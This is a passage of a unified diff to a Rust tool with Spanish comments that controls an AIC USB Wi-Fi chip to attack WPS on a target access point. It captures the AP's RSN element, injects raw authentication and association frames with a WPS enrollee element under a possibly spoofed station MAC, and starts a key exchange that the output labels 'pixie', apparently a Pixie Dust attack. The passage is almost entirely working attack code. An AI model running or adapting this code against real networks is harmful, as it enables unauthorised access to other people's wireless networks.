@@ -3978,17 +3978,37 @@ fn main() {
         }
         use rand::RngCore;
         let mut rng = rand::thread_rng();
+        let mut rng = rand::thread_rng();
+        let mut sta = STA_M;
         let Some((mon_vif, chip_mac)) = bring_up_mac(&h, &mut buf, VIF_MON, None, "MM_ADD_IF(mon_wpsreg)") else {
             println!("ERROR: no se pudo crear la vif monitor (WinUSB/driver)");
             std::process::exit(3);
         };
+        let sta_fw_vif = add_if_k(&h, &mut buf, VIF_STA, chip_mac, "MM_ADD_IF(sta_fw)").unwrap_or(mon_vif);
+        if std::env::var("AIC_WPS_STA_MAC").ok().is_none() {
+            sta = chip_mac;
+        }
         let band: u8 = if freq > 3000 { 1 } else { 0 };
-        let mut chp: Vec<u8> = vec![band, 0];
-        chp.extend_from_slice(&freq.to_le_bytes());
-        chp.extend_from_slice(&freq.to_le_bytes());
-        chp.extend_from_slice(&0u16.to_le_bytes());
-        chp.push(20); chp.push(0); chp.push(0);
-        let _ = send_c(&h, &mut buf, "MM_SET_CHANNEL", MM_SET_CHANNEL_REQ, TASK_MM, &chp, MM_SET_CHANNEL_REQ + 1, 2000);
+        // RSN IE del AP (beacon/probe, 6 s)
+        let mut rsn_ie: Option<Vec<u8>> = None;
+        {
+            let dl = Instant::now() + Duration::from_secs(6);
+            let mut db = vec![0u8; RX_URB_BUF];
+            while Instant::now() < dl {
+                let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(300)) {
+                    Ok(n) => n, Err(_) => continue,
+                };
+                for (rf, f) in rx_frames(&db, n) {
+                    let ft = (rf.fc >> 2) & 3;
+                    let st = (rf.fc >> 4) & 0xf;
+                    if ft == 0 && (st == 8 || st == 5) && rf.a3 == bssid && rsn_ie.is_none() {
+                        if let Some(ie) = parse_rsn_ie(f) { rsn_ie = Some(ie); }
+                    }
+                }
+                if rsn_ie.is_some() { break; }
+            }
+        }
+        println!("AIC_WPS_REG rsn={}", if rsn_ie.is_some() { "del AP" } else { "generica" });
         let prime = dh_prime();
         let privk = loop {
             let mut rb = [0u8; 192];
@@ -3996,18 +4016,101 @@ fn main() {
             let v = num_bigint::BigUint::from_bytes_be(&rb);
             if v >= num_bigint::BigUint::from(2u32) && v < prime { break v; }
         };
+        // Canal en vif STA
+        {
+            let mut chp: Vec<u8> = vec![band, 0];
+            chp.extend_from_slice(&freq.to_le_bytes());
+            chp.extend_from_slice(&freq.to_le_bytes());
+            chp.extend_from_slice(&0u16.to_le_bytes());
+            chp.push(20); chp.push(0); chp.push(0);
+            let _ = send_c(&h, &mut buf, "MM_SET_CHANNEL", MM_SET_CHANNEL_REQ, TASK_MM, &chp, MM_SET_CHANNEL_REQ + 1, 2000);
+        }
+        // ie_buf: RSN + WPS IE (enrollee)
+        let generic_rsn: [u8; 20] = [0x01,0x00, 0x00,0x0f,0xac,0x04, 0x01,0x00, 0x00,0x0f,0xac,0x04,
+                                     0x01,0x00, 0x00,0x0f,0xac,0x02, 0x00,0x00];
+        let rsn = rsn_ie.as_deref().unwrap_or(&generic_rsn);
+        let mut ie_buf: Vec<u8> = Vec::new();
+        ie_buf.push(48u8);
+        ie_buf.push(rsn.len().min(255) as u8);
+        ie_buf.extend_from_slice(&rsn[..rsn.len().min(255)]);
+        let wps_ie = select_wps_assoc_ie(wps_assoc_ie_std_requested(), sta);
+        ie_buf.extend_from_slice(&wps_ie);
+        let ie_len = ie_buf.len().min(256) as u16;
+        ie_buf.truncate(256);
+        ie_buf.resize(256, 0);
+        let wps_ie_use: Vec<u8> = wps_ie.clone();
+        let assoc_ie_link: Vec<u8> = wps_ie_use.clone();
+        // Raw auth/assoc (hasta 3 intentos)
+        let mgmt_status = wps_tx_status(freq, false, true);
+        let mut assoc_ok = false;
+        for _assoc_try in 1..=3u8 {
+            let auth = build_aic_mgmt_frame(0x00B0, bssid, sta, bssid, &[0, 0, 1, 0, 0, 0]);
+            let auth_pkt = build_aic_data_packet(&auth, mon_vif, 0xFF, mgmt_status, TXU_CNTRL_MGMT);
+            let _ = send_aic_data(&h, &auth_pkt, false);
+            let dl_auth = Instant::now() + Duration::from_secs(2);
+            let mut db = vec![0u8; RX_URB_BUF];
+            while Instant::now() < dl_auth {
+                let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(200)) { Ok(n) => n, Err(_) => continue };
+                let _ = rx_frames(&db, n).count();
+            }
+            // AssocReq
+            let assoc_req = build_aic_assoc_req_wps_ie(bssid, sta, &ssid_bytes, rsn_ie.as_deref(), &wps_ie_use);
+            let assoc_pkt = build_aic_data_packet(&assoc_req, mon_vif, 0xFF, mgmt_status, TXU_CNTRL_MGMT);
+            let _ = send_aic_data(&h, &assoc_pkt, false);
+            assoc_ok = false;
+            let dl_assoc = Instant::now() + Duration::from_secs(5);
+            while Instant::now() < dl_assoc {
+                let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(200)) { Ok(n) => n, Err(_) => continue };
+                for (rf, f) in rx_frames(&db, n) {
+                    let ft = (rf.fc >> 2) & 3; let st = (rf.fc >> 4) & 0xf;
+                    if ft == 0 && rf.a1 == sta && st == 1 {
+                        let fixed = 24usize;
+                        if f.len() >= fixed + 4 {
+                            let code = u16::from_le_bytes([f[fixed+2], f[fixed+3]]);
+                            if code == 0 { assoc_ok = true; }
+                        } else { assoc_ok = true; }
+                    }
+                }
+            }
+            println!("AIC_WPS_REG raw_assoc assoc_ok={}", assoc_ok);
+            if assoc_ok { break; }
+            std::thread::sleep(Duration::from_millis(300));
+        }
+        // SM_CONNECT en vif STA (estado firmware)
+        {
+            let mut psm: Vec<u8> = Vec::with_capacity(320);
+            psm.push(ssid_bytes.len().min(32) as u8);
+            let mut ssid_arr = vec![0u8; 32];
+            ssid_arr[..ssid_bytes.len().min(32)].copy_from_slice(&ssid_bytes[..ssid_bytes.len().min(32)]);
+            psm.extend_from_slice(&ssid_arr);
+            psm.push(0);
+            psm.extend_from_slice(&bssid);
+            psm.extend_from_slice(&freq.to_le_bytes());
+            psm.push(band); psm.push(0); psm.push(0);
+            psm.extend_from_slice(&[0u8; 3]);
+            psm.extend_from_slice(&0x0000_0008u32.to_le_bytes());
+            psm.extend_from_slice(&[0x88u8, 0x8E]);
+            psm.extend_from_slice(&ie_len.to_le_bytes());
+            psm.extend_from_slice(&3u16.to_le_bytes());
+            psm.push(0); psm.push(0); psm.push(0);
+            psm.push(sta_fw_vif);
+            psm.extend_from_slice(&[0u8; 2]);
+            psm.extend_from_slice(&ie_buf[..ie_len as usize]);
+            let _ = send_c(&h, &mut buf, "SM_CONNECT_FW", SM_CONNECT_REQ, TASK_SM, &psm, SM_CONNECT_CFM, 3000);
+        }
+        let data_vif = mon_vif;
         let link = WpsLink {
-            vif: mon_vif,
+            vif: data_vif,
             bssid,
-            sta: chip_mac,
-            ssid: ssid_bytes,
-            rsn_ie: None,
+            sta,
+            ssid: ssid_bytes.clone(),
+            rsn_ie,
             freq,
             stale: false,
             assocspoof: false,
             flood_ap: false,
             pbc: false,
-            assoc_ie: Vec::new(),
+            assoc_ie: assoc_ie_link,
             privk,
         };
         println!("AIC_WPS_REG start bssid={} freq={} sta={} pixie=1", mac_str(&bssid), freq, mac_str(&chip_mac));
